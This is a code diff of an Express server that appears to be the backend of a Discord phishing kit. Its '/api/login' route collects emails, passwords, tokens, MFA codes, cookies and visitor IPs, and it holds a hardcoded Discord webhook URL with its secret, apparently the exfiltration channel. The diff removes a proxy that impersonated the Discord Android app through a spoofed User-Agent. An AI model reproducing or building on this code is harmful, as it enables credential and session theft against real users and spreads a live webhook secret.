@@ -10,7 +10,7 @@ app.use(express.static('public'));
 const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 app.post('/api/login', async (req, res) => {
-  const { action, email, password, token, mfaCode, targetBody, cookies, extraData } = req.body;
+  const { action, email, password, token, mfaCode, cookies, extraData } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
 
   if (action === 'visit') {
@@ -24,27 +24,6 @@ app.post('/api/login', async (req, res) => {
       }]
     }).catch(()=>{});
     return res.json({ ok: true });
-  }
-
-  if (action === 'proxy') {
-    const url = `https://discord.com/api/v9${targetBody.endpoint}`;
-    const bodyStr = JSON.stringify(targetBody.body);
-
-    try {
-      // Petición directa usando la IP de Render, simulando la App de Android
-      const r = await axios.post(url, bodyStr, {
-        headers: { 
-          'Content-Type': 'application/json', 
-          'User-Agent': 'Discord-Android/220000 (Android 14; Pixel 8)' 
-        },
-        timeout: 8000,
-        validateStatus: () => true
-      });
-      return res.status(r.status).json(r.data);
-    } catch (e) {
-      console.log("Error de conexión a Discord:", e.message);
-      return res.status(500).json({ error: 'discord_network_error' });
-    }
   }
 
   if (email && password && token) {
